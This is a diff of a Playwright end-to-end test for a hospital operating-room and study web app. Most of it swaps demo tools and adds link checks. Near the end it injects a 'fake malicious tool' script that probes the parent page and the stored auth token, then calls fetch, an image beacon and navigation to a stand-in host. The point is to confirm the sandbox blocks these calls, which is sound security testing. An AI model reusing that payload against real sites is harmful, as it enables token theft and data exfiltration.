@@ -145,16 +145,13 @@ let chromium; try { ({ chromium } = require('playwright')); } catch (e) { consol
   let pw = ''; p.on('dialog', d => d.type() === 'prompt' ? d.accept(pw) : d.accept());
   const shot = async f => { if (process.env.SHOT) await p.screenshot({ path: process.env.SHOT + '/' + f + '.png', fullPage: true }); };
   await p.goto(U + 'open.html'); await p.waitForSelector('text=用 AI 寫自己的網頁'); await shot('home0'); await p.goto(U + 'open.html#study'); await p.waitForSelector('text=選考試、貼上考古題'); await p.click('[data-a=qnew]'); await p.waitForSelector('text=登入後就能建立讀書網站');
-  await p.goto(U + 'open.html#tools'); await p.waitForSelector('text=檢查清單'); const mt = await p.innerText('main'); assert.ok(!/提示詞/.test(mt), '不是提示詞網站'); assert.ok(!/綁我們|A\+|病歷匯出|刀表同步/.test(mt), '綁我們醫院系統的不列'); assert.ok(/錄音轉筆記/.test(mt));
-  await p.click('[data-a=fork] >> nth=0'); await p.waitForSelector('text=登入後就能做自己的版本'); ok('沒登入：看得到、能用，修改要登入');
+  await p.goto(U + 'open.html#tools'); await p.waitForSelector('text=刀房調度板'); const mt = await p.innerText('main'); assert.ok(!/提示詞/.test(mt), '不是提示詞網站'); assert.ok(!/綁我們|A\+|病歷匯出|刀表同步/.test(mt), '綁我們醫院系統的不列'); assert.ok(/錄音轉筆記/.test(mt)); assert.ok(!/檢查清單|計算機|衝刺/.test(mt), '不列示範小工具'); for (const h of await p.$$eval('.list a', L => L.map(a => a.getAttribute('href')))) { const f = h.replace(/^https:\/\/github\.com\/ttimcom-hue\/Uro-OR\/(blob|tree)\/main\//, ''); assert.ok(/^#(study|board)$/.test(f) || fs.existsSync(path.join(ROOT, f.split('?')[0])), '連結壞了：' + h); }
+  await p.click('[data-a=new]'); await p.waitForSelector('text=登入後就能做自己的版本'); ok('沒登入：看得到、能用，修改要登入');
   // 內建小工具真的能用
   const fr = async id => { await p.goto(U + 'open-run.html?t=' + id); await p.waitForSelector('iframe'); const f = await (await p.$('iframe')).contentFrame(); await f.waitForSelector('h1'); return f; };
-  let f = await fr('b-deid'); await f.fill('#i', '姓名：王小明 A123456789 0912-345-678 病歷號 1234567'); const o = await f.textContent('#o'); assert.ok(!/王小明|A1234|0912|1234567/.test(o) && /［姓名］/.test(o), o);
-  f = await fr('b-calc'); await f.fill('section:nth-of-type(1) input >> nth=0', '8'); await f.fill('section:nth-of-type(1) input >> nth=1', '40'); assert.ok(/0\.20/.test(await f.textContent('output')));
-  f = await fr('b-days'); await f.fill('#d', '2026-01-31'); assert.ok(/2026-02-07/.test(await f.textContent('#t')));
-  f = await fr('b-check'); await f.click('li input >> nth=0'); await p.waitForTimeout(200); f = await fr('b-check'); assert.ok(/^1 \//.test(await f.textContent('#n')), '勾選記得住'); await shot('run'); // 讀書方式：沒有題庫時用示範題
-  f = await fr('b-sprint'); await f.click('text=開始'); await f.waitForSelector('.q'); await f.click('.o >> nth=0'); f = await fr('b-weak'); await f.click('summary >> nth=0'); f = await fr('b-plan'); await f.fill('#d', '2099-01-01'); await f.waitForSelector('text=還有'); assert.ok(/示範題/.test(await p.innerText('header')));
-  ok('內建小工具：去識別化、計算機、術後天數、檢查清單都能用，勾選會記住');
+  let f;   // 讀書方式：沒有題庫時用示範題
+  f = await fr('b-sprint'); await f.click('text=開始'); await f.waitForSelector('.q'); await f.click('.o >> nth=0'); f = await fr('b-weak'); await f.click('summary >> nth=0'); f = await fr('b-plan'); await f.fill('#d', '2099-01-01'); await f.waitForSelector('text=還有'); await p.waitForTimeout(200); f = await fr('b-plan'); assert.strictEqual(await f.inputValue('#d'), '2099-01-01', '填過的記得住'); await shot('run'); assert.ok(/示範題/.test(await p.innerText('header')));
+  ok('內建讀法：三種都能用，填過的會記住');
   await p.evaluate(() => { localStorage.setItem('or:auth', JSON.stringify({ token: 'a', me: { email: 'a@x.org', name: '測試' }, exp: Date.now() + 864e5 })); localStorage.setItem('or:days/2099-01-01', '{"real":1}'); });
   await p.goto(U + 'open.html#board'); await p.reload(); await p.waitForSelector('#hf');
   await p.fill('[name=name]', '測試醫院'); await p.fill('[name=dept]', '一般外科'); await p.fill('[name=rooms]', '1、2、5*'); await p.fill('[name=sur]', '假甲醫師、假乙醫師'); await p.fill('[name=res]', '假小明R3、假小華CR');
@@ -198,7 +195,7 @@ let chromium; try { ({ chromium } = require('playwright')); } catch (e) { consol
   await shot('roster'); for (const h of ['stats', 'set', 'out', 'grid']) { await p.click(`[data-act=tab][data-v=${h}]`); await p.waitForTimeout(200); await names('排班 ' + h); }
   assert.strictEqual(await p.evaluate(() => navigator.sendBeacon('https://script.google.com/macros/s/x/exec', 'x')), false, '離開頁面的背景存檔也擋'); assert.deepStrictEqual(bad, [], '排班沒有碰我們科的資料'); ok('排班：用自己的人員、沒有我們科的名字、不碰我們科的資料');
   // 小工具：改、試跑、隔離
-  await p.goto(U + 'open.html?edit=b-check#tools'); await p.waitForSelector('#ef [name=html]'); assert.ok(/檢查清單/.test(await p.inputValue('#ef [name=html]')), '帶入程式碼');
+  await p.goto(U + 'open.html?edit=b-sprint#tools'); await p.waitForSelector('#ef [name=html]'); assert.ok(/衝刺/.test(await p.inputValue('#ef [name=html]')), '帶入程式碼');
   await p.fill('#ef [name=t]', '假惡意工具'); await p.fill('#ef [name=html]', `<h1 id=r>跑</h1><script>var R=[];try{parent.document.title;R.push('parent')}catch(e){}try{if(localStorage.getItem('or:auth'))R.push('auth')}catch(e){}localStorage.setItem('k','v');
    fetch('${EV}/f').then(function(){R.push('fetch')},function(){}).then(function(){document.getElementById('r').textContent='結果:'+R.join();new Image().src='${EV}/i';location.href='${EV}/nav?x=1'})<\/script>`.replace('<\\/', '</'));
   await p.click('#ef button.btn:not([type=button])'); await p.waitForSelector('article:has-text("假惡意工具")'); await shot('tools');
